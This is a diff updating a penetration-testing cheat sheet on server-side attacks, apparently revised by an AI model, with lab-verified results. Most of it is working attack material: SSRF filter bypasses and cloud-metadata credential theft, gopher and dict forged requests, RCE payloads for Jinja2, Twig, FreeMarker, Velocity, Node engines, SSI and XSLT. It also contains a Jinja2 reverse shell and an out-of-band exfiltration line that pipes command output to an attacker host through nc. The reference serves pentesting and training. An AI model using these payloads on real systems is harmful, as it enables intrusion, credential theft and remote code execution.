@@ -8,6 +8,8 @@ Server-side attacks target the application/server itself rather than the client 
 
 > [!note] Protocol reference — the XML document model that XSLT transforms and XXE abuse: [[Standards & Protocols/XML|XML]].
 
+> [!note] **Lab-checked 2026-12-21** on Kali: SSRF mock fetching via libcurl (loopback-filter bypasses, gopher across static curl 8.6 → 8.24, `dict://`); Jinja2 3.1.6, Twig 3.32, Nunjucks 3.2, Pug 3.0, EJS 7, Handlebars 4.7, Mustache 4.2, FreeMarker 2.3.34, Velocity 2.4.1; xsltproc (libxslt 1.1.45), JDK 25 XSLTC, Saxon-HE 12.5; Apache 2.4 mod_include; SSTImap vs a Flask app. Results quoted inline.
+
 ---
 
 ## Tools
@@ -16,10 +18,11 @@ Server-side attacks target the application/server itself rather than the client 
 |---|---|
 | `curl` / `Burp Suite` | Manual probing, Collaborator for OOB blind SSRF |
 | `ffuf` | Port/endpoint fuzzing through an SSRF pivot |
-| [Gopherus](https://github.com/tarunkant/Gopherus) | Generates `gopher://` payloads for MySQL, PostgreSQL, FastCGI, Redis, SMTP, Zabbix, memcache — requires Python 2 |
+| [Gopherus](https://github.com/tarunkant/Gopherus) | Generates `gopher://` payloads for MySQL, PostgreSQL, FastCGI, Redis, SMTP, Zabbix, memcache — requires Python 2 (not on Kali; use a `python:2.7` container) |
 | [SSTImap](https://github.com/vladko312/SSTImap) | Maintained fork of `tplmap` — detects template engine, reads/writes files, drops an OS shell |
 | [SSRFmap](https://github.com/swisskyrepo/SSRFmap) | Automates SSRF exploitation — internal port scan, cloud metadata fetch, fuzzing modules |
 | `nc` | Confirm outbound SSRF connections (`nc -lnvp <port>`) |
+| [interactsh](https://github.com/projectdiscovery/interactsh) | OOB DNS/HTTP catcher for blind SSRF/SSTI (`go install github.com/projectdiscovery/interactsh/cmd/interactsh-client@latest`) |
 
 ---
 
@@ -50,8 +53,8 @@ flowchart LR
 
 ```bash
 # Point the target parameter at your own listener
-nc -lnvp 8000
-curl -s "http://<TARGET_IP>:<PORT>/index.php" -d "dateserver=http://10.10.14.5:8000/ssrf&date=2024-01-01"
+nc -lnvp 8001
+curl -s "http://<TARGET_IP>:<PORT>/index.php" -d "dateserver=http://10.10.14.5:8001/ssrf&date=2024-01-01"
 # A connection on your listener = confirmed SSRF
 
 # Check whether the response is reflected (non-blind) or generic (blind)
@@ -83,6 +86,9 @@ curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://169.254.169.254/lat
 curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>&date=2024-01-01"
 # Returns AccessKeyId / SecretAccessKey / Token -> use directly with aws-cli
 
+# AWS IMDSv2 — needs PUT /latest/api/token then an X-aws-ec2-metadata-token header; a GET-only SSRF
+# gets 401 on v2-enforced instances. Empty/401 on AWS ≠ "not vulnerable" — report the SSRF, note v2.
+
 # Azure IMDS — needs a "Metadata: true" header (SSRF pivot usually can't add headers)
 curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://169.254.169.254/metadata/instance?api-version=2021-02-01&date=2024-01-01"
 
@@ -99,7 +105,7 @@ A vhost the server trusts (e.g. `dateserver.htb`) may 403/refuse direct access b
 
 ```bash
 # Baseline the 404, then fuzz for hidden endpoints via the SSRF param
-ffuf -w /opt/SecLists/Discovery/Web-Content/raft-small-words.txt \
+ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-small-words.txt \
   -u http://<TARGET_IP>/index.php -X POST \
   -H "Content-Type: application/x-www-form-urlencoded" \
   -d "dateserver=http://dateserver.htb/FUZZ.php&date=2024-01-01" \
@@ -111,6 +117,7 @@ ffuf -w /opt/SecLists/Discovery/Web-Content/raft-small-words.txt \
 ```bash
 curl -s "http://<TARGET_IP>/index.php" -d "dateserver=file:///etc/passwd&date=2024-01-01"
 ```
+Works wherever the fetcher is libcurl (PHP `curl_*`, many wrappers) or PHP's `file_get_contents`; Python `requests` refuses `file://` (no adapter), Java `URL` allows it.
 
 ### Filter / WAF Bypass
 
@@ -121,9 +128,18 @@ curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://2130706433/&date=20
 curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://0177.0.0.1/&date=2024-01-01"                 # octal
 curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://0x7f000001/&date=2024-01-01"                 # hex
 curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://127.1/&date=2024-01-01"                      # short form
-curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://[::1]/&date=2024-01-01"                      # IPv6 loopback
-curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://attacker.com@127.0.0.1/&date=2024-01-01"     # userinfo confusion — parser may read host after @
-curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://127.0.0.1#attacker.com&date=2024-01-01"      # fragment confusion
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://0/&date=2024-01-01"                          # 0 = this host on Linux
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://[::ffff:7f00:1]/&date=2024-01-01"            # IPv4-mapped IPv6
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://[::1]/&date=2024-01-01"                      # IPv6 loopback — only if the service listens on ::1
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://7f000001.nip.io/&date=2024-01-01"           # wildcard DNS → 127.0.0.1 (also 127-0-0-1.nip.io)
+```
+Lab: against a mock blocking the strings `127.0.0.1`/`localhost` (fetch via libcurl), decimal, octal, hex, `127.1`, `0`, `[::ffff:7f00:1]`, `7f000001.nip.io` and `127-0-0-1.nip.io` all reached the internal service; `[::1]` failed because the service listened on IPv4 only, and `127.0.0.1.nip.io` was blocked because it still *contains* `127.0.0.1`.
+
+**Allowlist confusion** — these defeat "URL must contain / start with the allowed host" checks, not an IP blocklist. Combine them with an encoded IP, or the literal `127.0.0.1` in them still trips a blocklist:
+
+```bash
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://allowed.com@2130706433/&date=2024-01-01"      # userinfo — host is what follows @
+curl -s "http://<TARGET_IP>/index.php" --data-urlencode "dateserver=http://2130706433/#allowed.com" -d "date=2024-01-01"   # fragment
 ```
 
 > [!tip]
@@ -132,8 +148,11 @@ curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://127.0.0.1#attacker.
 **DNS rebinding** — some filters resolve the hostname once to check it against a blacklist, then resolve it *again* when actually fetching. Point a domain you control at a DNS server that returns different answers on successive queries (first the real, allowed IP; then `127.0.0.1`/internal target) so the check and the fetch see different addresses:
 
 ```bash
-# Use a rebinding service, e.g. 1u.ms — encodes two IPs, alternates between them on repeated lookups
-curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://make-<ip1>-<ip2>.1u.ms/&date=2024-01-01"
+# 1u.ms rebinding name: make-<allowed-ip>-rebind-<internal-ip>-rr.1u.ms (dots or dashes in the IPs)
+dig +short make-1.2.3.4-rebind-127.0.0.1-rr.1u.ms        # answers alternate between the two IPs
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://make-1.2.3.4-rebind-127.0.0.1-rr.1u.ms/&date=2024-01-01"
+# Resolver caching means it's a race — repeat the request many times. (The older "make-<ip1>-<ip2>.1u.ms"
+# form returns NOERROR with no answer — checked.)
 ```
 
 > [!note]
@@ -174,7 +193,11 @@ gopher://dateserver.htb:80/_POST%20/admin.php%20HTTP%2F1.1%0D%0AHost:%20dateserv
 ```
 
 > [!warning]
-> The gopher URL itself sits inside a POST parameter that's already URL-encoded — you must URL-encode the **entire gopher URL a second time** before sending, or you'll get a "Malformed URL" error.
+> The gopher URL itself sits inside a POST parameter that's already URL-encoded — you must URL-encode the **entire gopher URL a second time** before sending (curl's `--data-urlencode "dateserver=$GOPHER"` does it for you), or the server-side decode turns `%0D%0A` into raw CRLF and the fetch fails.
+
+> [!important] **libcurl ≥ 8.22 refuses CR/LF in gopher selectors** (`Bad gopher selector, CR or LF not allowed`). Lab-bisected with static curl builds: the multi-line POST above reached the internal service on **8.6.0, 8.14.0, 8.18.0, 8.21.0** and was refused on **8.22.0, 8.23.0, 8.24.0**. So gopher-forged POSTs, and the multi-line Redis/MySQL/SMTP payloads Gopherus emits, only work when the *target's* libcurl is older than 8.22. On a newer target you still get **one line per request**:
+> - `gopher://host:port/_SINGLE%20LINE` — curl appends CRLF (verified on 8.24)
+> - `dict://host:port/CONFIG%20SET%20dir%20/tmp` — sends `CLIENT libcurl…`, your line, `QUIT` (verified). Enough for Redis inline commands one at a time; not for an HTTP POST.
 
 ```bash
 # Automate payload generation instead of building gopher URLs by hand (needs python2.7)
@@ -187,9 +210,9 @@ python2.7 gopherus.py --exploit mysql        # or: postgresql, fastcgi, redis, s
 No reflected response. Confirm out-of-band first — it doesn't depend on the app's response body at all:
 
 ```bash
-interactsh-client -server interactsh.com -n 1
-curl -s "http://<TARGET_IP>/index.php" -d "dateserver=https://<generated>.oast.fun&date=2024-01-01"
-# DNS/HTTP hit in the interactsh log = confirmed blind SSRF
+interactsh-client          # default public servers (oast.fun/.pro/.live/…); prints your unique <id>.oast.xx host
+curl -s "http://<TARGET_IP>/index.php" -d "dateserver=http://<id>.oast.fun/&date=2024-01-01"
+# DNS/HTTP hit in the interactsh log = confirmed blind SSRF (DNS-only hit = egress filtered but resolution works)
 ```
 
 If outbound DNS/HTTP is firewalled, fall back to differential behavior (error message A vs error message B) to still port-scan or enumerate files:
@@ -216,6 +239,7 @@ Occurs when user input lands in the **template string** itself (not just the val
 
 ```bash
 # Polyglot — breaks syntax across nearly every engine, provokes a 500 if vulnerable
+# (lab: Jinja2 raised TemplateSyntaxError "unexpected '<'")
 ${{<%[%'"}}%\.
 
 # Fingerprint decision tree — step 1, then branch on result
@@ -234,7 +258,7 @@ flowchart TD
     G -->|"dollar-brace"| FM["Freemarker / Mako"]
     G -->|"hash-brace"| PUG["Pug (Node)"]
     G -->|"angle-percent"| EJS["EJS / Underscore (Node)<br/>or ERB (Ruby)"]
-    G -->|"none, but this reflects"| HB["Handlebars / Mustache<br/>(logic-less: no arithmetic)"]
+    G -->|"none — error or empty"| HB["Handlebars (parse error on 7*7)<br/>Mustache (renders empty)"]
     G -->|"nothing at all"| NV["Not SSTI"]
     Q -->|"Yes"| R["Inject {{7*'7'}}"]
     R --> S{"Result"}
@@ -245,7 +269,7 @@ flowchart TD
     T -->|"No"| TW["Twig (PHP)"]
 ```
 
-> [!warning] **Two traps in the classic `{{7*7}}` → `{{7*'7'}}` tree.** (1) `7*'7'` is **49 in both Twig and Nunjucks** — PHP and JS both coerce the string to a number, while only Python repeats it. So a `49` does *not* mean Twig; it means "PHP or Node," and sending Nunjucks down a PHP gadget path wastes the engagement. Discriminate with `{{range}}`, a Nunjucks-only global. (2) **Handlebars and Mustache are logic-less** — they evaluate no arithmetic at all, so `{{7*7}}` renders empty and looks exactly like "not vulnerable." Probe those with `{{this}}` / `{{self}}` instead: reflection confirms a mustache-family engine even though no expression ever evaluates.
+> [!warning] **Two traps in the classic `{{7*7}}` → `{{7*'7'}}` tree.** (1) `7*'7'` is **49 in both Twig and Nunjucks** — PHP and JS both coerce the string to a number, while only Python repeats it. So a `49` does *not* mean Twig; it means "PHP or Node," and sending Nunjucks down a PHP gadget path wastes the engagement. Discriminate with `{{range}}`, a Nunjucks-only global. (2) **Handlebars and Mustache are logic-less** — no arithmetic. Lab: **Mustache** renders `{{7*7}}` as **empty** (looks exactly like "not vulnerable"); **Handlebars** throws a **parse error** (`Parse error on line 1`) — a 500 or stack trace, not empty. Probe with `{{this}}` (Handlebars → `[object Object]`) / `{{.}}` (Mustache): reflection confirms a mustache-family engine. (3) `{{range}}` is **not** Nunjucks-only — Jinja2 also has it (renders `<class 'range'>`) — but by the time you use it, `7*'7'` has already ruled Jinja2 out; within the `49` branch it splits cleanly: **Nunjucks prints the function source, Twig 3.32 renders empty** (both lab-verified).
 
 > [!tip]
 > Test everywhere the value ends up rendered, not just URL/form params — headers (`User-Agent`, `Referer`), cookies, and JSON body fields all get run through the same template engine in plenty of apps.
@@ -262,14 +286,17 @@ flowchart TD
 {{ lipsum.__globals__['os'].popen('id').read() }}
 {{ lipsum.__globals__.os.popen("bash -c 'bash -i >& /dev/tcp/10.10.14.5/9001 0>&1'").read() }}
 ```
+Lab (Jinja2 3.1.6): the `self.__init__.__globals__.__builtins__` read/`__import__` gadgets and both `lipsum` forms executed. `config` exists only under Flask (`render_template_string`), not plain Jinja2.
 
 ### Twig (PHP — Symfony)
 
 ```twig
 {{ _self }}
-{{ "/etc/passwd"|file_excerpt(1,-1) }}
+{{ "/etc/passwd"|file_excerpt(1,-1) }}      {# Symfony only — core Twig: "Unknown file_excerpt filter" #}
 {{ ['id'] | filter('system') }}
+{{ ['id'] | map('system') }}               {# same idea via map #}
 ```
+Lab (Twig 3.32.1, no sandbox): `filter('system')` and `map('system')` both returned `id` output (plus a PHP warning). In **sandbox mode** Twig only accepts closures there — a string callable is refused.
 
 > [!note]
 > `file_excerpt` is a Symfony-added Twig filter, not core Twig — core Twig has no built-in file-read primitive.
@@ -279,10 +306,19 @@ flowchart TD
 ```java
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
+Lab (FreeMarker 2.3.34, default `Configuration`): ran `id`. Blocked when the app sets `new_builtin_class_resolver` to `safer`/`allows_nothing` — then try `?api` / object-wrapper gadgets from PayloadsAllTheThings. Confirm FreeMarker with `${7*7}` → 49; `${7*'7'}` is a **parse error** there, not a number.
 
 ### Velocity (Java — Confluence/Jira)
 
+The classic payload below needs **`$class`** — Velocity Tools' `ClassTool` — in the template context (Confluence/Jira-style apps put tools there). On a plain Velocity engine it renders literally (lab: `$ex.waitFor()` came back as text). The core-only version needs nothing in the context:
+
 ```java
+## Core Velocity (lab: Velocity 2.4.1 default engine — returned id output)
+#set($s='')#set($rt=$s.getClass().forName('java.lang.Runtime'))#set($p=$rt.getRuntime().exec('id'))$p.waitFor()#set($in=$p.getInputStream())#set($c=$s.getClass().forName('java.lang.Character'))#foreach($i in [1..$in.available()])$s.valueOf($c.toChars($in.read()))#end
+```
+
+```java
+## With Velocity Tools' $class in context (lab: worked once ClassTool was added)
 #set($str=$class.inspect("java.lang.String").type)
 #set($chr=$class.inspect("java.lang.Character").type)
 #set($ex=$class.inspect("java.lang.Runtime").type.getRuntime().exec("id"))
@@ -322,29 +358,34 @@ Node is one of the most common stacks and had no path through the tree above. De
 | DotJS, Lodash | `{{= }}` | Yes |
 | DustJS | `{ }` | Yes |
 
-Once you know the delimiter, the payload is the same everywhere — Node hands you `child_process` through `process.mainModule`. Wrap this in whichever tag the engine uses:
+Once you know the delimiter, the payload is the same everywhere — get `child_process` from `process`. Wrap it in whichever tag the engine uses:
 
 ```javascript
+// Primary — Node ≥ 20.16 / 22.3: works in CommonJS AND ES-module apps
+process.getBuiltinModule("child_process").execSync("id").toString()
+// Fallback for older Node — CommonJS only: process.mainModule is UNDEFINED when the app is an ES module
 global.process.mainModule.require("child_process").execSync("id").toString()
 ```
+Lab (Node 22): in a CommonJS host both worked; in an ESM host every `mainModule` payload failed (Nunjucks, Pug, EJS) and every `getBuiltinModule` one worked. Modern Express/Next apps are increasingly ESM — lead with `getBuiltinModule`.
 
 ```bash
 # Nunjucks — no direct global access, so pivot through a constructor
-{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+{{range.constructor("return process.getBuiltinModule('child_process').execSync('id')")()}}
 
-# Pug — the universal payload in #{ }, or multi-line unbuffered code
-#{root.process.mainModule.require('child_process').spawnSync('cat', ['/etc/passwd']).stdout}
+# Pug — there is NO `root` in Pug scope (the old #{root.process…} payload errors: "reading 'process'"); use global
+#{global.process.getBuiltinModule('child_process').execSync('id')}
 
 # EJS / Underscore
-<%= global.process.mainModule.require("child_process").execSync("id").toString() %>
+<%= process.getBuiltinModule("child_process").execSync("id") %>
 ```
+All three lab-verified (Nunjucks 3.2.4, Pug 3.0.4, EJS 7.0.2).
 
 ```javascript
 // Blind / no output? Same three shapes as the rest of the note:
 // time-based
-global.process.mainModule.require("child_process").execSync("id && sleep 5").toString()
+process.getBuiltinModule("child_process").execSync("id && sleep 5").toString()
 // out-of-band
-global.process.mainModule.require("child_process").execSync("id | nc <ATTACKER_IP> 9001").toString()
+process.getBuiltinModule("child_process").execSync("id | nc <ATTACKER_IP> 9001").toString()
 ```
 
 > [!warning] **Handlebars RCE is version-bound, unlike the others.** The well-known `{{#with "s" as |string|}}…` chain was fixed in [GHSA-q42p-pg8m-cqh6](https://github.com/advisories/GHSA-q42p-pg8m-cqh6) and only lands on `< 3.0.7`, `>= 4.0.0 < 4.0.14`, or `>= 4.1.0 < 4.1.2`. On a patched Handlebars, template injection is still an information-disclosure/template-logic issue but **not** an RCE — check the version before promising a shell in a report.
@@ -354,13 +395,16 @@ global.process.mainModule.require("child_process").execSync("id | nc <ATTACKER_I
 ### SSTImap (Automation)
 
 ```bash
-git clone https://github.com/vladko312/SSTImap && cd SSTImap && pip3 install -r requirements.txt
+git clone https://github.com/vladko312/SSTImap && cd SSTImap
+python3 -m venv .venv && .venv/bin/pip install -r requirements.txt     # (Kali: no global pip installs)
 
-python3 sstimap.py -u "http://<TARGET_IP>/index.php?name=test"                          # detect engine + capabilities
-python3 sstimap.py -u "http://<TARGET_IP>/index.php?name=test" -D '/etc/passwd' './passwd'  # download file
-python3 sstimap.py -u "http://<TARGET_IP>/index.php?name=test" -S id                     # run one command
-python3 sstimap.py -u "http://<TARGET_IP>/index.php?name=test" --os-shell                # interactive shell
+.venv/bin/python sstimap.py -u "http://<TARGET_IP>/index.php?name=test"                          # detect engine + capabilities
+.venv/bin/python sstimap.py -u "http://<TARGET_IP>/index.php?name=test" -D '/etc/passwd' './passwd'  # download file
+.venv/bin/python sstimap.py -u "http://<TARGET_IP>/index.php?name=test" -S id                     # run one command
+.venv/bin/python sstimap.py -u "http://<TARGET_IP>/index.php?name=test" --os-shell                # interactive shell (-s)
+# POST body: -d 'name=test' (mark the point with * if several params); force an engine with -e Jinja2
 ```
+Lab: against a Flask `render_template_string` app, detection reported `Engine: Jinja2 — Shell command execution: ok, File read: ok`, and `-S id` returned the output.
 
 > [!tip]
 > For the remaining engines (Thymeleaf, Dust, Hogan, etc.), the identification/exploitation logic is the same — only the syntax changes. Check the PayloadsAllTheThings SSTI cheat sheet for the specific engine's RCE gadget.
@@ -383,6 +427,8 @@ Apache/IIS directive syntax embedded in HTML, commonly on `.shtml`/`.shtm`/`.stm
 <!--#printenv -->
 <!--#exec cmd="id" -->
 ```
+
+> [!note] **`exec` needs more than SSI being on.** Lab (Apache 2.4): with `Options +Includes` and mod_include alone, `exec` failed (`AH01371: unknown directive "exec"`) — Apache 2.4 gets `exec` from **mod_cgi/mod_cgid**; with mod_cgi loaded it returned `id`. With `Options +IncludesNOEXEC` it's refused (`AH01228: exec used but not allowed`) even with mod_cgi. `printenv`/`echo` worked in every case — so a working `printenv` with a failing `exec` means SSI is live but `exec` is off: pivot to `include virtual=` and the info leaks.
 
 Occurs wherever user input is written into a file the server later serves as SSI (file upload into web root, user input echoed into a stored `.shtml` page).
 
@@ -432,14 +478,20 @@ Product Version: <xsl:value-of select="system-property('xsl:product-version')" /
 ### LFI / SSRF
 
 ```xml
-<!-- document() — core XSLT 1.0 function, works on libxslt/Saxon/Xalan regardless of backend language -->
+<!-- document() — core XSLT 1.0, but it PARSES the target as XML. A non-XML file fails:
+     lab (libxslt): document('/etc/passwd') → "parser error : Start tag expected" — though the error
+     echoes the file's FIRST LINE (root:x:0:0:…), so a verbose error page still leaks something. -->
 <xsl:copy-of select="document('/etc/passwd')" />
-<xsl:value-of select="document('/etc/passwd')" />
+<!-- Aim it at XML files instead — configs, web.xml, *.config, pom.xml, .NET appsettings are often XML: -->
+<xsl:value-of select="document('/var/www/app/config.xml')//db/@pass" />
 
-<!-- document() also fetches remote URLs — free SSRF from the same primitive -->
+<!-- document() over HTTP = SSRF — but only where the XML stack still fetches URLs.
+     Lab: worked on JDK 25 XSLTC and Saxon-HE 12.5; FAILED on libxslt with libxml2 2.15
+     ("failed to load external entity") — recent libxml2 dropped built-in HTTP. -->
 <xsl:copy-of select="document('http://169.254.169.254/latest/meta-data/')" />
 
-<!-- XSLT 2.0+ only -->
+<!-- XSLT 2.0+ only (Saxon) — reads ANY text file, no XML requirement. Lab: Saxon read /etc/hostname;
+     libxslt → "Unregistered function"; JDK XSLTC → type error -->
 <xsl:value-of select="unparsed-text('/etc/passwd', 'utf-8')" />
 
 <!-- libxslt with PHP functions enabled — works on XSLT 1.0 too -->
@@ -447,7 +499,7 @@ Product Version: <xsl:value-of select="system-property('xsl:product-version')" /
 ```
 
 > [!tip]
-> Try `document()` first — it's core XSLT 1.0, so it works regardless of the backend language, unlike `php:function()` which needs PHP interop enabled.
+> Fingerprint first (`system-property('xsl:vendor')` — lab: `libxslt`, `Saxonica`, and `Apache Software Foundation (Xalan XSLTC)` for the JDK built-in), then pick: Saxon → `unparsed-text()` for any file; libxslt/Xalan → `document()` on XML files; PHP with `registerPHPFunctions()` → `php:function()`.
 
 ### RCE
 
@@ -489,7 +541,7 @@ Product Version: <xsl:value-of select="system-property('xsl:product-version')" /
 ```
 
 > [!note]
-> `msxsl:script` only executes under `XslCompiledTransform` with scripting explicitly enabled (`XsltSettings.TrustedXslt` / `EnableScript`) — disabled by default since .NET Framework 4.5.2. Xalan's Java extension functions require the app not to have locked down `FEATURE_SECURE_PROCESSING` on the `TransformerFactory`.
+> `msxsl:script` only executes under `XslCompiledTransform` with scripting explicitly enabled (`XsltSettings.TrustedXslt` / `EnableScript`) — disabled by default since .NET Framework 4.5.2. Xalan's Java extension functions require the app not to have locked down `FEATURE_SECURE_PROCESSING` on the `TransformerFactory` — and on **current JDKs the built-in processor refuses them by default**. Lab (JDK 25, default `TransformerFactory`): the payload above failed with *"Use of the extension function … is not allowed when extension functions are disabled … set 'jdk.xml.enableExtensionFunctions' to 'true'"*; with `-Djdk.xml.enableExtensionFunctions=true` it ran the command. Apps bundling standalone **Xalan-J**, or older JDKs, are the realistic targets. Saxon-HE has no Java extension functions at all (stylesheet compile error).
 
 ---
 
@@ -531,7 +583,8 @@ curl -s -X POST "http://<TARGET_IP>/checkout" -H "Content-Type: application/x-ww
 # Laravel/PHP — $fillable vs $guarded
 # If $guarded = [] → all fields bindable
 
-# Django — ModelForm without exclude → all fields
+# Django — ModelForm with fields = "__all__" (a ModelForm with neither fields nor exclude
+#   raises ImproperlyConfigured since Django 1.8); DRF ModelSerializer with fields = "__all__"
 # Spring — @ModelAttribute binds all matching fields
 
 # Node/Express — req.body spread into DB update
@@ -627,33 +680,37 @@ What you're up against per class, and where each control still leaks — useful 
 
 | Goal | Payload / Command |
 |---|---|
-| Confirm SSRF | point param at `nc -lnvp 8000` listener |
+| Confirm SSRF | point param at `nc -lnvp 8001` listener |
 | SSRF internal port scan | `ffuf ... -d "url=http://127.0.0.1:FUZZ/" -fr "<closed-port-error>"` |
 | SSRF cloud metadata (AWS) | `url=http://169.254.169.254/latest/meta-data/iam/security-credentials/` |
-| SSRF IP filter bypass | `http://2130706433/` (decimal) · `http://0x7f000001/` (hex) · `http://[::1]/` |
-| SSRF DNS rebinding | domain that resolves allowed IP first, `127.0.0.1` on re-lookup |
+| SSRF IP filter bypass | `http://2130706433/` · `http://0x7f000001/` · `http://0/` · `http://[::ffff:7f00:1]/` · `7f000001.nip.io` |
+| SSRF DNS rebinding | `make-<allowed-ip>-rebind-127.0.0.1-rr.1u.ms` — repeat until a fetch lands on the internal IP |
 | SSRF via PDF generator | `<iframe src="file:///etc/passwd">` in rendered HTML |
 | SSRF LFI | `url=file:///etc/passwd` |
-| SSRF → forged POST | `gopher://host:port/_POST%20...` (double URL-encode the whole thing) |
+| SSRF → forged POST | `gopher://host:port/_POST%20...` (double URL-encode; target libcurl **< 8.22** only) |
+| SSRF single-line command (any curl) | `dict://127.0.0.1:6379/CONFIG%20SET%20dir%20/tmp` or one-line `gopher://…/_CMD` |
 | SSTI polyglot probe | `${{<%[%'"}}%\.` |
 | SSTI engine fingerprint | `{{7*7}}` → `{{7*'7'}}` (Jinja2: `7777777`; **`49` = Twig *or* Nunjucks**) |
-| Split Twig vs Nunjucks | `{{range}}` resolves on Nunjucks (Node) only |
-| Logic-less engine check | `{{7*7}}` empty but `{{this}}` reflects → Handlebars / Mustache |
-| Node SSTI universal RCE | `global.process.mainModule.require("child_process").execSync("id").toString()` |
-| Nunjucks RCE | `{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}` |
-| Pug RCE | `#{root.process.mainModule.require('child_process').spawnSync('cat',['/etc/passwd']).stdout}` |
-| EJS RCE | `<%= global.process.mainModule.require("child_process").execSync("id").toString() %>` |
+| Split Twig vs Nunjucks | `{{range}}` → function source on Nunjucks, empty on Twig |
+| Logic-less engine check | `{{7*7}}` empty (Mustache) or parse error (Handlebars); `{{this}}` reflects |
+| Node SSTI universal RCE | `process.getBuiltinModule("child_process").execSync("id").toString()` (CJS + ESM) |
+| Nunjucks RCE | `{{range.constructor("return process.getBuiltinModule('child_process').execSync('id')")()}}` |
+| Pug RCE | `#{global.process.getBuiltinModule('child_process').execSync('id')}` |
+| EJS RCE | `<%= process.getBuiltinModule("child_process").execSync("id") %>` |
 | SSTI test surface | not just params — headers, cookies, JSON body fields |
 | Jinja2 RCE | `{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}` |
 | Twig RCE | `{{ ['id'] \| filter('system') }}` |
 | Freemarker RCE | `<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}` |
+| Velocity RCE (no tools) | `#set($s='')#set($rt=$s.getClass().forName('java.lang.Runtime'))…exec('id')` (see section) |
 | SSTImap shell | `python3 sstimap.py -u "<url>?name=test" --os-shell` |
-| SSI RCE | `<!--#exec cmd="id" -->` |
+| SSI RCE | `<!--#exec cmd="id" -->` (needs `+Includes` + mod_cgi; `printenv` works without) |
 | SSI via header (log poisoning) | `curl -A '<!--#exec cmd="id" -->' <target>` |
 | XSLT confirm | inject `<` to break the transform |
-| XSLT LFI/SSRF (language-agnostic) | `<xsl:value-of select="document('/etc/passwd')" />` |
+| XSLT fingerprint | `<xsl:value-of select="system-property('xsl:vendor')"/>` |
+| XSLT file read | `document('<xml file>')` (XML only) · Saxon: `unparsed-text('/etc/passwd')` |
+| XSLT SSRF | `document('http://…')` — Java/Saxon yes; modern libxslt no |
 | XSLT RCE (PHP) | `<xsl:value-of select="php:function('system','id')" />` |
-| XSLT RCE (Java/Xalan) | `rt:exec($rtobject,'id')` via `java.lang.Runtime` extension namespace |
+| XSLT RCE (Java/Xalan) | `rt:exec($rtobject,'id')` via `java.lang.Runtime` extension namespace (off by default on current JDKs) |
 | XSLT RCE (.NET) | `<msxsl:script language="C#">` inline code block |
 | Mass assignment | add `role`/`isAdmin` to register/update body; enumerate keys from GET response |
 | Open redirect | `?redirect=https://evil.com`; bypass with `target.com@evil.com`, `//evil.com`, Unicode dot |
@@ -666,5 +723,5 @@ What you're up against per class, and where each control still leaks — useful 
 ---
 
 *Created: 2026-07-14*
-*Updated: 2026-09-22*
-*Model: claude-opus-5*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
